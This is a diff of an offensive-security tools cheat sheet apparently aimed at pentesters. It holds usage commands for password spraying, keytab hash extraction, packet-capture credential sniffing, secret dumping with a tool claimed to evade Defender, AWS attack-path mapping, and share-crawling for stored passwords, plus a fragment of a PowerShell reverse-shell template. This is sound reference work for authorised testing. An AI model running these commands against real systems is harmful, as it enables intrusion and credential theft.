@@ -76,64 +76,93 @@ $${varClient}=New-Object System.Net.Sockets.TCPClient("${ip}",${port});$${varStr
 </script>
 
 
-## 🛠 Powershell Payload Generator Tool 
+# 🛠  Tools Collection
+
+<details>
+<summary><strong>🛠 Powershell Payload Generator Tool</strong></summary>
+
 - Always Generate unique Random words in payload.
 - AMSI Bypass.
 - Fast & Efficient
 
-Repo link:- [link](https://github.com/0xmrsecurity/All_Fast/blob/main/Generate-Payload/windows/Sl0t.sh)
-### Usage:-
+**Repo link:** [link](https://github.com/0xmrsecurity/All_Fast/blob/main/Generate-Payload/windows/Sl0t.sh)
+
+### Usage
 ```bash
 ./Slot.sh --lhost 192.168.x.x --lport 9001 --sport 8000
 ```
-## 🌐 IOXIDResolver
-- Resolve all IP Address of the Machine.(Ipv4 and IPv6 Both)
-- Resolve all interface Adress.
-- Also Resolve the hostname
 
-Repo link:- [link](https://github.com/mubix/IOXIDResolver/blob/main/IOXIDResolver.py)
-### Usage:-
+</details>
+
+<details>
+<summary><strong>🌐 IOXIDResolver</strong></summary>
+
+- Resolve all IP Address of the Machine (IPv4 and IPv6 Both).
+- Resolve all interface Address.
+- Also Resolve the hostname.
+
+**Repo link:** [link](https://github.com/mubix/IOXIDResolver/blob/main/IOXIDResolver.py)
+
+### Usage
 ```bash
-python3 IOXIDResolver.py -t  192.168.xx.xx
+python3 IOXIDResolver.py -t 192.168.xx.xx
 ```
 
-## 🥅 NetSpray
-- Spray Passwords and Hash in all Protocals.
+</details>
 
-Repo link:- [link](https://github.com/0xmrsecurity/NetExec-Stuff)
-### Usage:-
+<details>
+<summary><strong>🥅 NetSpray</strong></summary>
+
+- Spray Passwords and Hash in all Protocols.
+
+**Repo link:** [link](https://github.com/0xmrsecurity/NetExec-Stuff)
+
+### Usage
 ```bash
 NetSpray <protocols|all> <targets> -u <username> [-p <password> | -H <hash>]
 ```
-## 🌐 username-anarchy  &&  🌐 GenUser_list.sh
+
+</details>
+
+<details>
+<summary><strong>🌐 username-anarchy </strong></summary>
+
 - Generating variation of usernames.
 
-Repo link:- [username-anarchy](https://github.com/urbanadventurer/username-anarchy)
-### Usage:-
+**Repo links:**
+- [username-anarchy](https://github.com/urbanadventurer/username-anarchy)
+- [GenUser_list](https://github.com/0xmrsecurity/All_Fast/blob/main/Generate-Userlist/GenUser_list.sh)
+
+### Usage
 ```bash
-./username-anarchy -i users.txt  > valid-user.lst 
+./username-anarchy -i users.txt > valid-user.lst
 ```
-Repo link:- [GenUser_list](https://github.com/0xmrsecurity/All_Fast/blob/main/Generate-Userlist/GenUser_list.sh)
-### Usage:-
+
 ```bash
-./GenUser_list.sh -h 
+./GenUser_list.sh -h
 *****************************************
 *           GenUser_list.sh             *
 *****************************************
 Usage: ./GenUser_list.sh -i input_user.lst
 ```
 
-## 🌐 KeyTabExtract
-- Extract creds from keytab file.
-- For Example Below
+</details>
 
-Repo link:- [KeyTabExtract](https://github.com/sosdave/KeyTabExtract/blob/master/keytabextract.py)
-### Usage:-
+<details>
+<summary><strong>🌐 KeyTabExtract</strong></summary>
+
+- Extract creds from keytab file.
+
+**Repo link:** [KeyTabExtract](https://github.com/sosdave/KeyTabExtract/blob/master/keytabextract.py)
+
+### Usage
 ```bash
 python3 KeyTabExtract.py /path/to/krb5.keytab
 ```
+
+**Example Output:**
 ```bash
-└─# python3 KeyTabExtract.py /home/0xmr/krb5.keytab 
+└─# python3 KeyTabExtract.py /home/0xmr/krb5.keytab
 [*] RC4-HMAC Encryption detected. Will attempt to extract NTLM hash.
 [*] AES256-CTS-HMAC-SHA1 key found. Will attempt hash extraction.
 [*] AES128-CTS-HMAC-SHA1 hash discovered. Will attempt hash extraction.
@@ -144,19 +173,33 @@ python3 KeyTabExtract.py /path/to/krb5.keytab
         AES-256 HASH : 6de7510ba5a852dc1dea141a8bda6xxxxxx25db6d04a133713feaddbbc19f6ba8
         AES-128 HASH : 5dde7468f96xxxxxfb326cb09ac28ee0
 ```
-## 🌐 trufflehog
+
+</details>
+
+<details>
+<summary><strong>🌐 trufflehog</strong></summary>
+
 - Find .git File leaks.
 
-Repo link:- [trufflehog](https://github.com/trufflesecurity/trufflehog)
-### Usage:-
+**Repo link:** [trufflehog](https://github.com/trufflesecurity/trufflehog)
+
+### Usage
 ```bash
-trufflehog file://$(pwd)   #It scan the current Directory for Git leaks....
+trufflehog file://$(pwd)   # It scan the current Directory for Git leaks....
 ```
-## 🌐 PCredz
+
+</details>
+
+<details>
+<summary><strong>🌐 PCredz && netcredz</strong></summary>
+
 - PCredz is a tool written in python that can extract clear-text credentials such as credit card numbers, POP, SMTP, FTP, Kerberos AS-REQ hashes from a network packet capture or a live interface.
 
-Repo link:- [PCredz](https://github.com/lgandx/PCredz)
-### Usage:-
+**Repo links:**
+- [PCredz](https://github.com/lgandx/PCredz)
+- [netcredz](https://raw.githubusercontent.com/joey-melo/netcredz/refs/heads/main/netcredz.py)
+
+### Usage
 ```bash
 # Extract Secrets
 ./pcredz -f file.pcap
@@ -166,13 +209,22 @@ hashcat -m 5600 NTLMv2.txt /usr/share/wordlist/rockyou.txt
 ./Pcredz -f capture.pcap --disable NTLM --disable Kerberos
 
 ./pcredz -i eth0 -v      # Capture live Interface
+
+# netcredz
+python3 netcredz -f capture.pcap
 ```
-## 🚈 silph.exe
-- This tool will able to bypass and Dump all secrets like Sam hashes,lsa and dcc2 Hashes.
+
+</details>
+
+<details>
+<summary><strong>🚈 silph.exe</strong></summary>
+
+- This tool will able to bypass and Dump all secrets like Sam hashes, lsa and dcc2 Hashes.
 - Non Detectable by Defender.
 
-Repo link:- sliph.exe
-### Usage:-
+**Repo link:** sliph.exe
+
+### Usage
 ```bash
 PS C:\Users\Administrator\Desktop> ./silph.exe -dcc2 -lsa -sam
 
@@ -213,39 +265,82 @@ dpapi_userkey: 0x8b68be9ef724xxxxxxxxx3559e10078e36e8ab32
 NL$KM: 0x8dd28e6754cxxxxxxx953b95b46a2b366
 ```
 
-## 🐒 Ip2cloud & ip2provider
-- Both tool help us to find the vendor Ip, where it's is hosted like aws,gcp,azure or etc...
+</details>
 
-Rep0 link:-[ip2cloud Github](https://github.com/devanshbatham/ip2cloud)
-### Usage:-
+<details>
+<summary><strong>🐒 Ip2cloud & ip2provider</strong></summary>
+
+- Both tools help us to find the vendor IP, where it is hosted like AWS, GCP, Azure or etc...
+
+**Repo links:**
+- [ip2cloud Github](https://github.com/devanshbatham/ip2cloud)
+- [ip2provider Github](https://github.com/oldrho/ip2provider)
+
+### Usage
 ```bash
 echo $IP | ip2cloud
 ```
-Repo link:-[ip2provider Github](https://github.com/oldrho/ip2provider)
-### Usage:-
+
 ```bash
 ./ip2provider.py $IP
 ```
-## ⛷️ cloudfox
+
+</details>
+
+<details>
+<summary><strong>⛷️ cloudfox</strong></summary>
+
 - CloudFox helps you gain situational awareness in unfamiliar cloud environments.
 - It’s an open source command line tool created to help penetration testers and other offensive security professionals find exploitable attack paths in cloud infrastructure.
 
-Repo link:-[Cloudfox Github](https://github.com/BishopFox/cloudfox)
-### Usage:-
+**Repo link:** [Cloudfox Github](https://github.com/BishopFox/cloudfox)
+
+### Usage
 ```bash
 # Create a profile
 aws configure --profile <Profile Name>
 
 # Got some pentesting stuff
 cloudfox aws --profile <Profile Name> all-checks
+
+  cloudfox aws inventory 
+  cloudfox aws principals
+  cloudfox aws all-checks
 ```
-## 💀 dsnap
-- Gold Mine tool to find the snapshot and Download it (EBS=They are like virtual Machine Hardisk.)
 
-Repo link:-[dsnap](https://github.com/dsnap/dsnap)
-- [Resources Blog](https://www.techwithtyler.dev/cloud-security/tools/dsnap)
+</details>
 
-### Usage:-
+<details>
+<summary><strong>☁️ pmapper</strong></summary>
+
+- AWS IAM privilege escalation / permissions graphing tool.
+- Builds a graph of principals and their effective permissions.
+- Helps identify privilege escalation paths and visualize IAM relationships.
+
+### Usage
+
+```bash
+# Create the graph for a specific profile and region(s)
+pmapper --profile <$PROFILE> graph create --include-regions <$REGION>
+
+# Visualize the graph (SVG output)
+pmapper --account <$ACCOUNT_ID> visualize --filetype svg
+
+# Example
+pmapper --account 950639281904 visualize --filetype svg
+```
+
+</details>
+
+<details>
+<summary><strong>💀 dsnap</strong></summary>
+
+- Gold Mine tool to find the snapshot and Download it (EBS = They are like virtual Machine Hardisk.)
+
+**Repo link:** [dsnap](https://github.com/dsnap/dsnap)  
+**Resources Blog:** [link](https://www.techwithtyler.dev/cloud-security/tools/dsnap)
+
+### Usage
 ```bash
 # Configure Profile
 aws configure --profile <ProfileName>
@@ -257,13 +352,14 @@ dsnap --profile <profileName> --region <awsRegion> list
 dsnap --profile <profileName> --region <awsRegion> get <snapshot id>
 ```
 
-## ⛷️Snyk && OpenGrep
-- Gold Mine Tool for Source Code Review. Find Open Vulnerbility in Open Source Codes.
+</details>
 
+<details>
+<summary><strong>⛷️ Snyk && OpenGrep</strong></summary>
 
-<img width="800" height="800" alt="image" src="https://github.com/user-attachments/assets/435e76b5-0865-4124-8c9f-58c3b651b9bb" />
+- Gold Mine Tool for Source Code Review. Find Open Vulnerability in Open Source Codes.
 
-### Snyk Usage:-
+### Snyk Usage
 ```bash
 # Scan Current Directory Files
 snyk code test .
@@ -271,7 +367,8 @@ snyk code test .
 # Normal Scan
 snyk test
 ```
-### OpenGrep Usage:-
+
+### OpenGrep Usage
 ```bash
 # Auto Scan
 opengrep scan --config auto .
@@ -286,18 +383,22 @@ opengrep scan --config p/python file.py
 opengrep scan --config p/javascript file.js
 ```
 
-## MANSPIDER
+</details>
+
+<details>
+<summary><strong>🕷️ MANSPIDER</strong></summary>
+
 - MANSPIDER is a tool that allows us to crawl through network shares to find clear text credentials. It uses regex filters to identify passwords saved within filetypes such as docx, xlsx, xml etc.
 
-### Usage:-
-```bash
--c --> content regex parser  (content like pass, cred, api)
--e --> file extension parser (extension like txt py exe conf)
--f --> file name parser (file name file1 file2 file2)
-```
+### Flags
+- `-c` → content regex parser (content like pass, cred, api)
+- `-e` → file extension parser (extension like txt py exe conf)
+- `-f` → file name parser (file name file1 file2 file2)
+
+### Usage Examples
 ```bash
 # Searching for filenames with creds
-manspider $IP -f passw pass password passwd pwd cred creds credential credentials secret secrets key keys token tokens auth authentication login logon user username admin administrator account accounts api apikey api_key access accesskey db database db_pass db_password db_user db_username connection connectionstring conn connstr network config configuration -d $DOMAIN -u $USER -p $PASSWD
+manspider $IP -c uid description deleteAllUsers Domain Server Dump BindPass BindUser Pass User passw password passwd pwd credentials creds secret user fresher token apikey api_key connectionstring conn_str -e py sh rb ps1 xlsx csv docx pdf txt xml json yaml yml ini conf cfg properties env log md rtf odt -d $DOMAIN -u '$USER' -p '$PASS'
 
 # Searching for spreadsheets with *password* in the filename
 manspider $IP -f passw pass password passwd pwd cred creds secret secrets token tokens auth login logon key keys -e xlsx csv ods tsv xlsm xls -d $DOMAIN -u $USER -p $PASSWD
@@ -329,5 +430,6 @@ manspider $IP -e ovpn rdp pcf vpn -f vpn rdp remote gateway -d $DOMAIN -u $USER 
 
 # Searching for scripts that may contain hardcoded creds
 manspider $IP -e ps1 psm1 bat cmd sh bash zsh py rb pl vbs js ts -c passw password passwd secret token apikey credential -d $DOMAIN -u $USER -p $PASSWD
-
 ```
+
+</details>
